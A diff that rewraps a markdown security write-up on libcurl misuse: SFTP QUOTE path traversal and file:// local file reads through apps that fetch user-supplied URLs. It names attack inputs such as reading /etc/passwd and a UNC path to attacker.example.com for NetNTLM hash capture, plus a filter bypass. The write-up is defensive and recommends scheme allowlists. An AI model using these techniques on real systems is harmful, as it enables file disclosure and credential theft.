@@ -2,12 +2,16 @@
 
 ## Overview
 
-Two traversal techniques when apps wrap libcurl without scheme/path restrictions:
+Two traversal techniques when apps wrap libcurl without scheme/path
+restrictions:
 
-1. **SFTP QUOTE command path traversal** — `../` in SFTP QUOTE (rename, rm, mkdir) passed unsanitized → operations outside intended dir
-2. **`file://` scheme local file read** — apps accepting user URLs proxied through libcurl without allowlist → read arbitrary local files via `file://`
+1. **SFTP QUOTE command path traversal** — `../` in SFTP QUOTE (rename, rm,
+   mkdir) passed unsanitized → operations outside intended dir
+2. **`file://` scheme local file read** — apps accepting user URLs proxied
+   through libcurl without allowlist → read arbitrary local files via `file://`
 
-Real vuln is in apps passing user input to libcurl without restricting schemes/sanitizing paths. libcurl maintainers treat both as **intended**.
+Real vuln is in apps passing user input to libcurl without restricting
+schemes/sanitizing paths. libcurl maintainers treat both as **intended**.
 
 Severity: P2–P3.
 
@@ -18,18 +22,22 @@ Severity: P2–P3.
 **SFTP QUOTE traversal:**
 
 - App with file mgmt (upload, rename, move, delete) backed by libcurl SFTP
-- User filenames/paths flow into `CURLOPT_POSTQUOTE`/`CURLOPT_PREQUOTE` without sanitization
+- User filenames/paths flow into `CURLOPT_POSTQUOTE`/`CURLOPT_PREQUOTE` without
+  sanitization
 
 **`file://` scheme abuse:**
 
-- App accepts URL param + fetches contents server-side (webhook, avatar, doc import, proxy)
-- No scheme allowlist — `file://`, `gopher://`, `dict://` accepted with `http://`/`https://`
+- App accepts URL param + fetches contents server-side (webhook, avatar, doc
+  import, proxy)
+- No scheme allowlist — `file://`, `gopher://`, `dict://` accepted with
+  `http://`/`https://`
 
 ---
 
 ## Technique 1: SFTP QUOTE Path Traversal
 
-`Curl_get_pathname` copies QUOTE path args without stripping `../`. Affected ops: `rename`, `rm`, `mkdir`, `rmdir`, `ln`, `symlink`.
+`Curl_get_pathname` copies QUOTE path args without stripping `../`. Affected
+ops: `rename`, `rm`, `mkdir`, `rmdir`, `ln`, `symlink`.
 
 ```c
 #include <stdio.h>
@@ -98,14 +106,20 @@ HTTP/1.1 200 OK
 **file:// abuse:**
 
 - Response body contains `root:` for `/etc/passwd`
-- Windows + UNC (`file:////attacker.example.com/share`) → outbound SMB → NetNTLM hash capture
+- Windows + UNC (`file:////attacker.example.com/share`) → outbound SMB → NetNTLM
+  hash capture
 
 ---
 
 ## Key Takeaways
 
-- **libcurl doesn't sanitize SFTP QUOTE paths** — app responsibility. Strip `../` before `CURLOPT_POSTQUOTE`.
-- **libcurl honors `file://` by design.** Vuln = apps accepting user URLs without scheme allowlist.
-- **Scheme allowlist = correct fix** — explicit allowlist (`http`, `https`), reject others at input validation.
-- **Double-slash bypasses naive filters** — sanitizers checking only `../` miss `//`-prefixed paths.
-- **Windows `file://` + UNC = NTLM hash capture** — even without reading file, outbound SMB = lateral movement primitive.
+- **libcurl doesn't sanitize SFTP QUOTE paths** — app responsibility. Strip
+  `../` before `CURLOPT_POSTQUOTE`.
+- **libcurl honors `file://` by design.** Vuln = apps accepting user URLs
+  without scheme allowlist.
+- **Scheme allowlist = correct fix** — explicit allowlist (`http`, `https`),
+  reject others at input validation.
+- **Double-slash bypasses naive filters** — sanitizers checking only `../` miss
+  `//`-prefixed paths.
+- **Windows `file://` + UNC = NTLM hash capture** — even without reading file,
+  outbound SMB = lateral movement primitive.
